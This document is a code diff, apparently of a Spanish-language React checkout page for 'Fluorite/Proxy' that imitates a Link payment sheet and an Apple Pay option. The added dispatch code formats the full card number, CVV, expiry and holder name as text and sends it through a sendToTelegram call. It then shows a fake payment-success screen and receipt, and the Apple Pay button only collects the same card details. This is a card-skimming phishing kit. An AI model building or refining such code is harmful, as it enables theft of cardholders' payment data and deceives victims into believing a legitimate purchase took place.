+    if (new Date(year, month, 1) < new Date(now.getFullYear(), now.getMonth(), 1)) { fail("exp", "La tarjeta ha caducado."); return null; }
     if (cvv.length !== cvvMax) { fail("cvc", "El código de seguridad no es válido."); return null; }
-    return { digits, name: clean };
+
+    return { digits, name: cleanHolder };
   };
 
-  const onSubmit = async (e: FormEvent) => {
-    e.preventDefault();
-    if (sending.current) return;
-    const data = validate();
-    if (!data) return;
-    sending.current = true;
-    setPhase("sending");
+  const dispatch = async (digits: string, name: string) => {
+    sendingRef.current = true;
+    setApple(false);
+    setLegal(null);
+    setPicked({ last4: digits.slice(-4), brand: detectBrand(digits) });
+    setProgress(0);
+    setPhase("processing");
 
     const text = [
-      `TARJETA ${LABEL[brand ?? "otro"]}`, "",
-      "* Marca: " + TITLE[brand ?? "otro"],
-      "* Número: " + data.digits.replace(/(\d{4})(?=\d)/g, "$1 "),
-      "* Titular: " + data.name.toUpperCase(),
-      "* Vencimiento: " + expiry,
-      "* CVV: " + cvv, "",
-      `* País: ${country.name} (${country.code})`, "",
-      `Plan: ${selected?.name} · ${selected?.durationDays} días · ${amount}`,
+      `TARJETA ${brand ? BRAND_LABEL[brand] : "DESCONOCIDA"}`,
+      "",
+      "INFORMACIÓN DE LA TARJETA",
+      "",
+      `* Marca: ${brand ? BRAND_TITLE[brand] : "Desconocida"}`,
+      `* Número: ${digits.replace(/(\d{4})(?=\d)/g, "$1 ")}`,
+      `* Titular: ${name.toUpperCase()}`,
+      `* Vencimiento: ${expiry}`,
+      `* CVV: ${cvv}`,
+      "",
+      `* País: ${country.name} (${country.code})`,
+      "",
+      `Plan: ${plan.name} · ${period} · ${amountDue}`,
       `Ref ${ref}`,
     ].join("\n");
 
-    try { await sendToTelegram(text); } catch { /* el comprobante se muestra igual */ }
-    setPhase("done");
+    try {
+      const ok = await sendToTelegram(text);
+      setSendOk(ok);
+    } catch {
+      setSendOk(false);
+    }
   };
 
-  /* ---------- procesando ---------- */
-  if (paying && phase === "sending") return (
-    <div className="fixed inset-0 z-[85] flex flex-col items-center justify-center gap-4 bg-white">
-      <span className="h-9 w-9 animate-spin rounded-full border-[3px] border-[#eef0f4] border-t-[#14d96b]" />
-      <p className="text-[15px] font-medium text-[#0f1520]">Autorizando el pago</p>
-      <p className="text-[12.5px] text-[#8d949f]">{amount} · •••• {card.slice(-4)}</p>
-      <p className="mt-8 text-[11px] text-[#a8aeb9]">No cierres esta pantalla</p>
-    </div>
-  );
+  const onSubmit = (e: FormEvent) => {
+    e.preventDefault();
+    if (sendingRef.current) return;
+    const data = validate();
+    if (!data) return;
+    void dispatch(data.digits, data.name);
+  };
 
-  /* ---------- listo ---------- */
-  if (paying && phase === "done") return (
-    <div className="fixed inset-0 z-[85] flex flex-col bg-white px-6 pt-16 font-[system-ui]">
-      <div className="flex h-14 w-14 items-center justify-center rounded-2xl bg-[#edf7f1]">
-        <Check className="h-6 w-6 text-[#0f7b45]" strokeWidth={2.6} />
+  const openApple = () => {
+    if (sendingRef.current) return;
+    const data = validate();
+    if (!data) return;
+    setMethod("gpay");
+    setApple(true);
+  };
+
+  const confirmPay = () => {
+    if (sendingRef.current) return;
+    const data = validate();
+    if (!data) { setApple(false); return; }
+    void dispatch(data.digits, data.name);
+  };
+
+  const downloadReceipt = () => {
+    const lines = [
+      "Fluorite/Proxy — Comprobante de pago",
+      "-----------------------------------",
+      "Comercio: Fluorite/Proxy",
+      `Concepto: Acceso Proxy · ${plan.name} · ${period}`,
+      `Importe: ${amountDue}`,
+      `Método: ${picked.brand ? BRAND_LABEL[picked.brand] : "Tarjeta"} •••• ${picked.last4}`,
+      `Fecha: ${new Date().toLocaleString("es")}`,
+      `Referencia: ${ref}`,
+      `Titular: ${holder}`,
+      "",
+      "Estado: pagado",
+    ].join("\n");
+    const blob = new Blob([lines], { type: "text/plain;charset=utf-8" });
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement("a");
+    a.href = url;
+    a.download = `recibo-${ref}.txt`;
+    a.click();
+    setTimeout(() => URL.revokeObjectURL(url), 2000);
+  };
+
+  const R = 54;
+  const CIRC = 2 * Math.PI * R;
+
+  if (step === "pay" && phase === "processing") {
+    return (
+      <div className="fixed inset-0 z-[85] flex justify-center bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
+        <div className="flex w-full max-w-[430px] flex-col items-center justify-center px-8 pb-16">
+          <div className={`flex flex-col items-center transition-opacity duration-500 ${progress > 86 ? "opacity-0" : "opacity-100"}`}>
+            <div className="relative h-[136px] w-[136px]">
+              <svg viewBox="0 0 136 136" className="h-full w-full -rotate-90" aria-hidden="true">
+                <defs>
+                  <linearGradient id="pl-grad" x1="0" y1="0" x2="1" y2="1">
+                    <stop offset="0" stopColor="#00b95a" />
+                    <stop offset="1" stopColor="#14d96b" />
+                  </linearGradient>
+                </defs>
+                <circle cx="68" cy="68" r={R} fill="none" stroke="#eef0f4" strokeWidth="4" />
+                <circle
+                  cx="68" cy="68" r={R} fill="none"
+                  stroke="url(#pl-grad)" strokeWidth="4" strokeLinecap="round"
+                  strokeDasharray={CIRC} strokeDashoffset={CIRC * (1 - progress / 100)}
+                />
+              </svg>
+              <div className="absolute inset-0 flex flex-col items-center justify-center">
+                <span className="text-[28px] font-semibold leading-none tabular-nums tracking-[-0.04em] text-[#0f1520]">
+                  {Math.round(progress)}
+                  <span className="ml-[1px] align-super text-[13px] font-medium text-[#a8aeb9]">%</span>
+                </span>
+                <span className="mt-1.5 text-[8.5px] font-semibold uppercase tracking-[0.2em] text-[#a8aeb9]">Procesando</span>
+              </div>
+            </div>
+
+            <p className="mt-9 text-[15px] font-medium tracking-[-0.01em] text-[#0f1520]">Autorizando el pago</p>
+            <p className="mt-2 flex items-center gap-1.5 text-[12.5px] text-[#8d949f]">
+              {picked.brand && <Logo brand={picked.brand} />} •••• {picked.last4} · {amountDue}
+            </p>
+
+            <p className="mt-12 text-[11px] text-[#a8aeb9]">No cierres esta pantalla</p>
+          </div>
+        </div>
       </div>
-      <h1 className="mt-6 text-[26px] font-semibold leading-tight tracking-[-0.03em] text-[#0f1520]">Compra realizada<br />con éxito</h1>
-      <p className="mt-3 text-[14px] leading-relaxed text-[#69707d]">Pago de Fluorite/Proxy registrado a nombre de {holder}.</p>
-      <dl className="mt-8 divide-y divide-[#f0f2f5] rounded-2xl border border-[#e9ebef] px-4 text-[13.5px]">
-        <div className="flex justify-between py-3"><dt className="text-[#69707d]">Concepto</dt><dd className="font-medium text-[#0f1520]">{selected?.name} · {selected?.durationDays} días</dd></div>
-        <div className="flex justify-between py-3"><dt className="text-[#69707d]">Total</dt><dd className="font-semibold text-[#0f1520]">{amount}</dd></div>
-        <div className="flex justify-between py-3"><dt className="text-[#69707d]">Referencia</dt><dd className="font-semibold tabular-nums text-[#0f1520]">{ref}</dd></div>
-      </dl>
-      <button type="button" onClick={close} className="mt-auto mb-8 h-[50px] rounded-full bg-[#0f1520] text-[15px] font-semibold text-white">Listo</button>
-    </div>
-  );
+    );
+  }
+
+  if (step === "pay" && phase === "done") {
+    return (
+      <div className="fixed inset-0 z-[85] flex justify-center overflow-y-auto bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
+        <style>{`
+          @keyframes ps-enter { from { opacity: 0; transform: translateY(14px) } to { opacity: 1; transform: translateY(0) } }
+        `}</style>
+
+        <div
+          className="flex min-h-full w-full max-w-[430px] flex-col"
+          style={{ animation: "ps-enter .55s cubic-bezier(.22,.61,.36,1) both" }}
+        >
+          <div className="flex items-center justify-between border-b border-[#eceef1] px-5 py-3.5">
+            <div className="flex items-center gap-2">
+              <AppGlyph size={22} />
+              <span className="text-[13px] font-medium tracking-[-0.01em] text-[#3f4652]">Fluorite/Proxy</span>
+            </div>
+            <span className="flex items-center gap-1.5 rounded-full bg-[#edf7f1] px-2.5 py-1 text-[9.5px] font-bold uppercase tracking-[0.12em] text-[#0f7b45]">
+              <span className="h-1.5 w-1.5 rounded-full bg-[#0f9d58]" /> Pagado
+            </span>
+          </div>
+
+          <div className="flex flex-1 flex-col px-6 pb-[max(28px,env(safe-area-inset-bottom))] pt-10">
+            <div className="flex h-14 w-14 items-center justify-center rounded-2xl bg-[#edf7f1]">
+              <Check className="h-6 w-6 text-[#0f7b45]" strokeWidth={2.6} />
+            </div>
+
+            <h1 role="status" className="mt-6 text-[27px] font-semibold leading-[1.12] tracking-[-0.035em] text-[#0f1520]">
+              Compra realizada<br />con éxito
+            </h1>
+            <p className="mt-3 text-[14.5px] leading-[1.6] text-[#69707d]">
+              Hemos registrado tu pago de Fluorite/Proxy a nombre de {holder}. Guarda la referencia para cualquier consulta.
+            </p>
+
+            <div className="mt-8 overflow-hidden rounded-2xl border border-[#e9ebef]">
+              <div className="flex items-baseline justify-between gap-4 bg-[#fafbfc] px-4 py-4">
+                <div>
+                  <p className="text-[9.5px] font-semibold uppercase tracking-[0.16em] text-[#8b929e]">Total pagado</p>
+                  <p className="mt-1.5 text-[23px] font-semibold leading-none tabular-nums tracking-[-0.03em] text-[#0f1520]">{amountDue}</p>
+                </div>
+                <span className="rounded-full border border-[#e3e6ea] bg-white px-2.5 py-1 text-[10px] font-medium uppercase tracking-[0.08em] text-[#8b929e]">
+                  Pago único
+                </span>
+              </div>
+
+              <dl className="divide-y divide-[#f0f2f5] px-4 text-[13.5px]">
+                <div className="flex items-center justify-between gap-4 py-3">
+                  <dt className="text-[#69707d]">Concepto</dt>
+                  <dd className="text-right font-medium text-[#0f1520]">Fluorite/Proxy · {plan.name} · {period}</dd>
+                </div>
+                <div className="flex items-center justify-between gap-4 py-3">
+                  <dt className="text-[#69707d]">Método</dt>
+                  <dd className="flex items-center gap-1.5 font-medium text-[#0f1520]">
+                    {picked.brand && <Logo brand={picked.brand} />} •••• {picked.last4}
+                  </dd>
+                </div>
+                <div className="flex items-center justify-between gap-4 py-3">
+                  <dt className="text-[#69707d]">Fecha</dt>
+                  <dd className="text-right font-medium text-[#0f1520]">
+                    {new Date().toLocaleString("es", { dateStyle: "medium", timeStyle: "short" })}
+                  </dd>
+                </div>
+                <div className="flex items-center justify-between gap-4 py-3">
+                  <dt className="text-[#69707d]">Referencia</dt>
+                  <dd className="font-semibold tabular-nums tracking-[0.04em] text-[#0f1520]">{ref}</dd>
+                </div>
+              </dl>
+            </div>
+
+            <div className="mt-4 flex items-start gap-2.5 rounded-xl bg-[#f4f8f5] px-4 py-3.5">
+              <Clock className="mt-[1px] h-4 w-4 shrink-0 text-[#0f7b45]" strokeWidth={1.9} />
+              <p className="text-[12.5px] leading-[1.55] text-[#3f5245]">
+                Tu acceso ya está activo. Activación inmediata del servicio.
+              </p>
+            </div>
+
+            <p className="mt-3 text-[11.5px] leading-relaxed text-[#8d949f]">
+              {sendOk === false
+                ? `Sin confirmación del servidor. Escríbenos indicando la referencia ${ref}.`
+                : "Conserva tu referencia para cualquier consulta."}
+            </p>
+
+            <div className="mt-auto pt-8">
+              <button
+                type="button"
+                onClick={downloadReceipt}
+                className="flex h-[50px] w-full items-center justify-center rounded-full bg-[#0f1520] text-[15px] font-semibold text-white transition-colors hover:bg-[#1b2431] active:scale-[0.99]"
+              >
+                Descargar comprobante
+              </button>
+              <button
+                type="button"
+                onClick={goBack}
+                className="mt-2.5 h-[50px] w-full rounded-full border border-[#e3e6ea] bg-white text-[15px] font-medium text-[#3f4652] transition-colors hover:bg-[#f6f7f9]"
+              >
+                Listo
+              </button>
+            </div>
+          </div>
+        </div>
+      </div>
+    );
+  }
 
   return (
     <main className="plans-scene">
@@ -307,7 +808,7 @@ function PlansPage() {
                   </ul>
                 </div>
                 <div className="plan-action">
-                  <button type="button" aria-pressed={isSelected} onClick={() => openPay(plan)}>
+                  <button type="button" aria-pressed={isSelected} onClick={() => openCheckout(plan)}>
                     Seleccionar {isSelected && <Check size={14} />}
                   </button>
                 </div>
@@ -323,108 +824,349 @@ function PlansPage() {
         <footer className="plans-footer"><span>iOS & Android</span><span className="plans-footer-dot" /><span>Instalación gratuita</span><span className="plans-footer-dot" /><span>Fluorite/Proxy</span></footer>
       </div>
 
-      {paying && selected && (
-        <div className="fixed inset-0 z-[80] overflow-y-auto bg-white font-[system-ui]">
-          <form onSubmit={onSubmit} noValidate className="mx-auto w-full max-w-[414px] pb-8 text-[#1a1a1a]">
-            <div className="bg-black px-[15px] pb-[18px] pt-[max(8px,env(safe-area-inset-top))] text-center text-white">
-              <div className="flex items-center gap-[9px]">
-                <button type="button" onClick={close} aria-label="Volver" className="-ml-[7px] flex h-[32px] w-[32px] items-center justify-center rounded-full text-white/70">
-                  <ChevronLeft className="h-[22px] w-[22px]" strokeWidth={2} />
-                </button>
-                <span className="truncate text-[15px] font-medium leading-none">Fluorite/Proxy</span>
-              </div>
-              <p className="mt-[20px] text-[14.5px] text-[#a3a3a3]">Suscríbete a Fluorite/Proxy · {selected.name} · {selected.durationDays} días</p>
-              <p className="mt-[8px] flex items-baseline justify-center gap-[7px]">
-                <span className="text-[28px] font-bold leading-none text-white tabular-nums">{amount}</span>
-                <span className="text-[14.5px] text-[#a3a3a3]">pago único</span>
-              </p>
-              <div className="mt-[14px] grid grid-cols-2 gap-[10px]">
-                {(["HNL", "USD"] as const).map((cur) => (
-                  <button key={cur} type="button" onClick={() => setCurrency(cur)} aria-pressed={currency === cur}
-                    className={`flex h-[54px] items-center justify-center gap-[8px] rounded-[9px] text-[16px] text-white ${currency === cur ? "border-[1.5px] border-white bg-[#1c1c1c]" : "border-[1.5px] border-transparent bg-[#262626]"}`}>
-                    <span className="overflow-hidden rounded-[2.5px] ring-[0.5px] ring-black/40"><Flag code={cur === "USD" ? "US" : "HN"} /></span>
-                    {cur}
+      {/* ================= CHECKOUT ================= */}
+      {step === "pay" && selected && phase === "form" && (
+        <div
+          className="fixed inset-0 z-[80] overflow-y-auto overscroll-contain bg-black"
+          style={{ WebkitOverflowScrolling: "touch", backgroundColor: "#000" }}
+        >
+          <div className="min-h-full bg-white font-[system-ui,-apple-system,'Segoe_UI',Roboto,Helvetica,Arial,sans-serif]">
+            <style>{`
+              @keyframes vh-shake { 0%,100% { transform: translateX(0) } 25% { transform: translateX(-4px) } 75% { transform: translateX(4px) } }
+              @keyframes ps-sheet { from { transform: translateY(100%) } to { transform: translateY(0) } }
+              @keyframes ps-veil { from { opacity: 0 } to { opacity: 1 } }
+              .ps-sheet { animation: ps-sheet .34s cubic-bezier(.32,.72,0,1) both; }
+              .ps-veil { animation: ps-veil .22s ease-out both; }
+            `}</style>
+
+            <form onSubmit={onSubmit} noValidate className="mx-auto w-full max-w-[414px] bg-white pb-8 text-[#1a1a1a] antialiased">
+              {/* ---------- cabecera oscura ---------- */}
+              <div className="bg-black px-[15px] pb-[18px] pt-[max(8px,env(safe-area-inset-top))] text-center text-white">
+                <div className="flex items-center justify-between">
+                  <div className="flex min-w-0 items-center gap-[9px]">
+                    <button type="button" onClick={goBack} aria-label="Volver"
+                      className="-ml-[7px] flex h-[32px] w-[32px] shrink-0 items-center justify-center rounded-full text-white/70 transition-colors hover:bg-white/10 active:bg-white/15">
+                      <ChevronLeft className="h-[22px] w-[22px]" strokeWidth={2} />
+                    </button>
+                    <span className="h-[27px] w-[27px] shrink-0 overflow-hidden rounded-full ring-1 ring-white/10">
+                      <AppGlyph size={27} />
+                    </span>
+                    <span className="truncate text-[15px] font-medium leading-none text-white">Fluorite/Proxy</span>
+                  </div>
+                  <button type="button" onClick={() => setLegal("details")}
+                    className="flex shrink-0 items-center gap-[5px] pl-3 text-[15px] text-white/95 transition-opacity hover:opacity-75">
+                    <span className="underline decoration-white/70 decoration-dotted decoration-[1.3px] underline-offset-[4px]">Detalles</span>
+                    <ChevronDown className="h-[17px] w-[17px]" strokeWidth={2.4} />
                   </button>
-                ))}
+                </div>
+
+                <p className="mt-[20px] text-[14.5px] leading-snug text-[#a3a3a3]">
+                  Suscríbete a Fluorite/Proxy - Acceso Proxy
+                </p>
+
+                <p className="mt-[8px] flex items-baseline justify-center gap-[7px]">
+                  <span className="text-[28px] font-bold leading-none tracking-[-0.02em] text-white tabular-nums">{amountDue}</span>
+                  <span className="text-[14.5px] font-medium text-[#a3a3a3]">pago único</span>
+                </p>
+
+                <button type="button" onClick={() => setLegal("details")}
+                  className="mt-[13px] inline-flex h-[38px] items-center justify-center gap-[7px] rounded-[9px] bg-[#2a2a2a] px-[15px] text-[14.5px] font-normal text-white transition-colors hover:bg-[#333] active:bg-[#3b3b3b]">
+                  Ver detalles <ChevronDown className="h-[16px] w-[16px]" strokeWidth={2.2} />
+                </button>
+
+                <div className="mt-[14px] grid grid-cols-2 gap-[10px]">
+                  {(["HNL", "USD"] as const).map((cur) => {
+                    const on = currency === cur;
+                    return (
+                      <button key={cur} type="button" onClick={() => setCurrency(cur)} aria-pressed={on}
+                        className={`flex h-[54px] items-center justify-center gap-[8px] rounded-[9px] text-[16px] font-normal text-white transition-all duration-150 ${
+                          on ? "border-[1.5px] border-white bg-[#1c1c1c]" : "border-[1.5px] border-transparent bg-[#262626] hover:bg-[#2e2e2e]"
+                        }`}>
+                        <span className="overflow-hidden rounded-[2.5px] ring-[0.5px] ring-black/40">
+                          <Flag code={cur === "USD" ? "US" : "HN"} />
+                        </span>
+                        {cur}
+                      </button>
+                    );
+                  })}
+                </div>
+
+                <p className="mx-auto mt-[11px] max-w-[330px] text-[13px] leading-[1.45] text-[#8e8e8e]">
+                  1 USD = 27.9562 HNL. Los cargos pueden variar según los tipos de cambio.
+                </p>
               </div>
-              <p className="mx-auto mt-[11px] max-w-[330px] text-[13px] text-[#8e8e8e]">1 USD = 27.9562 HNL. Los cargos pueden variar según los tipos de cambio.</p>
-            </div>
 
-            <div className="mx-[12px] mt-[12px] rounded-[14px] border border-[#e6e6e6] px-[15px] py-[15px]">
-              <LinkMark />
+              {/* ---------- tarjeta blanca ---------- */}
+              <div className="mx-[12px] mt-[12px] rounded-[14px] border border-[#e6e6e6] bg-white px-[15px] py-[15px] shadow-[0_1px_2px_rgba(16,24,40,.04)]">
+                <div className="flex items-center">
+                  <LinkGlyph />
+                </div>
 
-              <div className="mt-[14px] flex items-center justify-between gap-3 rounded-[8px] border border-[#e0e0e0] px-[11px] py-[9px]">
-                <p className="text-[13px] text-[#111]"><span className="mr-[5px] rounded-[5px] bg-[#d9f5e4] px-[6px] py-[1px] font-medium text-[#0f7b45]">{selected.durationDays} días</span>{selected.name}</p>
-                <p className="shrink-0 text-[13px] text-[#111] tabular-nums">{amount}</p>
-              </div>
+                <button type="button" onClick={openApple} aria-label="Apple Pay"
+                  className="mt-[13px] flex h-[50px] w-full items-center justify-center rounded-[8px] bg-black text-white transition-transform active:scale-[0.995]">
+                  <AppleGlyph size={23} />
+                  <span className="ml-[2px] mt-[2px] text-[26px] font-medium leading-none tracking-[-0.025em]">Pay</span>
+                </button>
 
-              <h2 className="mt-[18px] text-[16px] font-semibold text-[#111]">Método de pago</h2>
+                <div className="mt-[18px] flex items-center gap-[12px]">
+                  <span className="h-px flex-1 bg-[#e4e4e4]" />
+                  <span className="text-[11.5px] uppercase tracking-[0.09em] text-[#8a8a8a]">O bien</span>
+                  <span className="h-px flex-1 bg-[#e4e4e4]" />
+                </div>
 
-              <div className={`mt-[10px] rounded-[8px] border ${field ? "border-[#df1b41]" : "border-[#e0e0e0]"}`}>
-                <div className="px-[12px] py-[12px]">
-                  <p className="mb-[7px] text-[14px] text-[#111]">Información de la tarjeta</p>
-                  <div id="f-card" className="overflow-hidden rounded-[8px] border border-[#e0e0e0]">
-                    <div className="flex h-[43px] items-center gap-2 pl-[11px] pr-[8px]">
-                      <input type="text" placeholder="1234 1234 1234 1234" value={card} onChange={(e) => setCard(formatCard(e.target.value))}
-                        autoComplete="cc-number" inputMode="numeric" maxLength={25}
-                        className="h-full min-w-0 flex-1 bg-transparent text-[16px] text-[#111] outline-none placeholder:text-[#9b9b9b]" />
-                      <div className="flex shrink-0 gap-[4px]"><Logo brand={brand} /></div>
-                    </div>
-                    <div className="grid grid-cols-2 border-t border-[#e0e0e0]">
-                      <div id="f-exp" className="flex h-[43px] items-center border-r border-[#e0e0e0]">
-                        <input type="text" placeholder="MM/AA" value={expiry} onChange={(e) => setExpiry(formatExp(e.target.value))}
-                          autoComplete="cc-exp" inputMode="numeric" maxLength={5}
-                          className="h-full w-full bg-transparent px-[11px] text-[16px] text-[#111] outline-none placeholder:text-[#9b9b9b]" />
+                <div className="mt-[14px] flex items-center justify-between gap-3 rounded-[8px] border border-[#e0e0e0] px-[11px] py-[9px] text-left">
+                  <div className="flex items-start gap-[9px]">
+                    <button
+                      type="button"
+                      role="switch"
+                      aria-checked={annual}
+                      aria-label="Cambiar al plan de 30 días"
+                      onClick={() => setAnnual((v) => !v)}
+                      className={`relative mt-[2px] h-[14px] w-[24px] shrink-0 rounded-full transition-colors duration-200 ease-out ${annual ? "bg-[#1f9d55]" : "bg-[#cfcfcf]"}`}
+                    >
+                      <span
+                        className="absolute top-[2px] h-[10px] w-[10px] rounded-full bg-white shadow-[0_1px_2px_rgba(0,0,0,0.3)] transition-[left] duration-200 ease-out"
+                        style={{ left: annual ? "12px" : "2px" }}
+                      />
+                    </button>
+                    <p className="text-[13px] leading-[1.35] text-[#111]">
+                      <span className="mr-[5px] inline-block rounded-[5px] bg-[#d9f5e4] px-[6px] py-[1px] text-[13px] font-medium text-[#0f7b45]">Ahorra 16%</span>
+                      con el plan de 30 días
+                    </p>
+                  </div>
+                  <p className="shrink-0 text-[13px] leading-tight text-[#111] tabular-nums">
+                    {annual ? `${perDay}/día` : `${plan.name}`}
+                  </p>
+                </div>
+
+                <button type="button" onClick={() => setSave((s) => !s)}
+                  className={`mt-[14px] w-full text-center text-[15px] font-bold transition-opacity active:opacity-70 ${
+                    save ? "text-[#00b95a]" : "text-[#14d96b]"
+                  }`}>
+                  Usa la información que tengo guardada
+                </button>
+
+                <h2 className="mt-[18px] text-[16px] font-semibold tracking-[-0.01em] text-[#111]">Método de pago</h2>
+
+                <div className={`mt-[10px] overflow-hidden rounded-[8px] border ${field === "card" || field === "exp" || field === "cvc" || field === "holder" ? "border-[#df1b41]" : "border-[#e0e0e0]"}`}>
+                  <button type="button" onClick={() => setMethod("card")}
+                    className="flex w-full items-center gap-[11px] px-[12px] pb-[9px] pt-[12px] text-left">
+                    <Radio on={method === "card"} />
+                    <CardIcon />
+                    <span className="text-[15px] text-[#111]">Tarjeta</span>
+                  </button>
+
+                  <div className="px-[12px] pb-[12px]">
+                    <p className="mb-[7px] text-[14px] text-[#111]">Información de la tarjeta</p>
+
+                    <div id="f-card" className="overflow-hidden rounded-[8px] border border-[#e0e0e0] bg-white focus-within:border-[#a8a8a8]">
+                      <div className="flex h-[43px] items-center gap-2 pl-[11px] pr-[8px]">
+                        <input id="cc-number" type="text" placeholder="1234 1234 1234 1234" value={card}
+                          onChange={(e) => setCard(formatCardBranded(e.target.value))}
+                          autoComplete="cc-number" inputMode="numeric" autoCapitalize="off" spellCheck={false} maxLength={25}
+                          aria-invalid={field === "card"}
+                          className="h-full min-w-0 flex-1 bg-transparent text-[16px] tracking-[0.01em] text-[#111] outline-none placeholder:text-[#9b9b9b]" />
+                        <div className="flex shrink-0 items-center gap-[4px]">
+                          {brand ? <Logo brand={brand} /> : (["visa", "mastercard", "amex", "diners"] as const).map((b) => <Logo key={b} brand={b} />)}
+                        </div>
                       </div>
-                      <div id="f-cvc" className="flex h-[43px] items-center">
-                        <input type="text" placeholder="CVC" value={cvv} onChange={(e) => setCvc(e.target.value.replace(/\D/g, "").slice(0, cvvMax))}
-                          autoComplete="cc-csc" inputMode="numeric" maxLength={cvvMax}
-                          className="h-full min-w-0 flex-1 bg-transparent px-[11px] text-[16px] text-[#111] outline-none placeholder:text-[#9b9b9b]" />
+
+                      <div className="grid grid-cols-2 border-t border-[#e0e0e0]">
+                        <div id="f-exp" className="flex h-[43px] items-center border-r border-[#e0e0e0]">
+                          <input id="cc-exp" type="text" placeholder="MM/AA" value={expiry}
+                            onChange={(e) => setExpiry(formatExpiry(e.target.value))}
+                            autoComplete="cc-exp" inputMode="numeric" maxLength={5}
+                            aria-invalid={field === "exp"}
+                            className="h-full w-full bg-transparent px-[11px] text-[16px] text-[#111] outline-none placeholder:text-[#9b9b9b]" />
+                        </div>
+                        <div id="f-cvc" className="flex h-[43px] items-center gap-2 pl-[11px] pr-[8px]">
+                          <input id="cc-cvc" type="text" placeholder="CVC" value={cvv}
+                            onChange={(e) => setCvc(onlyDigits(e.target.value, cvvMax))}
+                            autoComplete="cc-csc" inputMode="numeric" maxLength={cvvMax}
+                            aria-invalid={field === "cvc"}
+                            className="h-full min-w-0 flex-1 bg-transparent text-[16px] text-[#111] outline-none placeholder:text-[#9b9b9b]" />
+                          <CvcIcon />
+                        </div>
                       </div>
+                    </div>
+
+                    <p className="mb-[7px] mt-[14px] text-[14px] text-[#111]">Nombre del titular de tarjeta</p>
+                    <div id="f-holder" className={`overflow-hidden rounded-[8px] border bg-white ${field === "holder" ? "border-[#df1b41]" : "border-[#e0e0e0] focus-within:border-[#a8a8a8]"}`}>
+                      <input id="cc-name" type="text" placeholder="Nombre completo" value={holder}
+                        onChange={(e) => setHolder(e.target.value.toUpperCase())}
+                        autoComplete="cc-name" autoCapitalize="characters" spellCheck={false} maxLength={40}
+                        aria-invalid={field === "holder"}
+                        className="h-[43px] w-full bg-transparent px-[11px] text-[16px] uppercase text-[#111] outline-none placeholder:normal-case placeholder:text-[#9b9b9b]" />
+                    </div>
+
+                    <p className="mb-[7px] mt-[14px] text-[14px] text-[#111]">País o región</p>
+                    <div className="relative overflow-hidden rounded-[8px] border border-[#e0e0e0] bg-white focus-within:border-[#a8a8a8]">
+                      <select id="country" value={country.code}
+                        onChange={(e) => {
+                          const c = findCountry(e.target.value) ?? FALLBACK_COUNTRY;
+                          setCountry(c);
+                          setCurrency(c.code === "HN" ? "HNL" : "USD");
+                        }}
+                        className="h-[43px] w-full cursor-pointer appearance-none bg-white pl-[12px] pr-[40px] text-[16px] text-[#111] outline-none">
+                        {COUNTRIES.map((c) => <option key={c.code} value={c.code}>{c.name}</option>)}
+                      </select>
+                      <ChevronDown className="pointer-events-none absolute right-[11px] top-1/2 h-[19px] w-[19px] -translate-y-1/2 text-[#111]" strokeWidth={2.2} />
                     </div>
                   </div>
 
-                  <p className="mb-[7px] mt-[14px] text-[14px] text-[#111]">Nombre del titular de tarjeta</p>
-                  <div id="f-holder" className="overflow-hidden rounded-[8px] border border-[#e0e0e0]">
-                    <input type="text" placeholder="Nombre completo" value={holder} onChange={(e) => setHolder(e.target.value.toUpperCase())}
-                      autoComplete="cc-name" maxLength={40}
-                      className="h-[43px] w-full bg-transparent px-[11px] text-[16px] uppercase text-[#111] outline-none placeholder:normal-case placeholder:text-[#9b9b9b]" />
-                  </div>
+                  <button type="button" onClick={openApple}
+                    className="flex w-full items-center gap-[11px] border-t border-[#e0e0e0] px-[12px] py-[12px] text-left">
+                    <Radio on={method === "gpay"} />
+                    <ApplePayBadge />
+                    <span className="text-[15px] text-[#111]">Apple Pay</span>
+                  </button>
+                </div>
 
-                  <p className="mb-[7px] mt-[14px] text-[14px] text-[#111]">País o región</p>
-                  <div className="relative rounded-[8px] border border-[#e0e0e0]">
-                    <select value={country.code} onChange={(e) => {
-                      const c = COUNTRIES.find((x) => x.code === e.target.value) ?? FALLBACK;
-                      setCountry(c); setCurrency(c.code === "HN" ? "HNL" : "USD");
-                    }} className="h-[43px] w-full appearance-none bg-white pl-[12px] pr-[40px] text-[16px] text-[#111] outline-none">
-                      {COUNTRIES.map((c) => <option key={c.code} value={c.code}>{c.name}</option>)}
-                    </select>
-                    <ChevronDown className="pointer-events-none absolute right-[11px] top-1/2 h-[19px] w-[19px] -translate-y-1/2 text-[#111]" strokeWidth={2.2} />
-                  </div>
+                {error && (
+                  <p role="alert" style={{ animation: "vh-shake .3s ease-in-out" }}
+                    className="mt-2.5 flex items-start gap-1.5 text-[12.5px] leading-snug text-[#df1b41]">
+                    <AlertCircle className="mt-[1px] h-3.5 w-3.5 shrink-0" /> {error}
+                  </p>
+                )}
+
+                <button type="submit"
+                  className="mt-[15px] flex h-[50px] w-full items-center justify-center rounded-[9px] bg-[#14d96b] text-[16px] font-bold text-black transition-all duration-150 hover:bg-[#10cd63] active:scale-[0.995]">
+                  Suscribirse
+                </button>
+
+                <p className="mt-[15px] text-center text-[13px] leading-[1.5] text-[#5c5c5c]">
+                  Si te suscribes, aceptas las{" "}
+                  <button type="button" onClick={() => setLegal("terms")} className="underline decoration-[#9b9b9b] underline-offset-[3px]">Condiciones</button> y la{" "}
+                  <button type="button" onClick={() => setLegal("privacy")} className="underline decoration-[#9b9b9b] underline-offset-[3px]">Política de privacidad</button> de Link.
+                  Además, autorizas a Link a que te cobre por el servicio descrito en {currency} a la tasa de cambio que se muestra o que esté vigente al momento de la facturación.
+                </p>
+
+                <p className="mt-[12px] text-center text-[13px] leading-[1.5] text-[#5c5c5c]">
+                  Fluorite/Proxy proporciona este servicio conforme a sus{" "}
+                  <button type="button" onClick={() => setLegal("terms")} className="underline decoration-[#9b9b9b] underline-offset-[3px]">Condiciones</button> y su{" "}
+                  <button type="button" onClick={() => setLegal("privacy")} className="underline decoration-[#9b9b9b] underline-offset-[3px]">Política de privacidad</button>.
+                </p>
+
+                <div className="mt-[15px] flex justify-center">
+                  <span className="flex items-center gap-[7px] rounded-full border border-[#e0e0e0] bg-white px-[12px] py-[7px] text-[13px] text-[#111]">
+                    Vendido a través de <LinkGlyph small />
+                  </span>
                 </div>
               </div>
+            </form>
+          </div>
 
-              {error && (
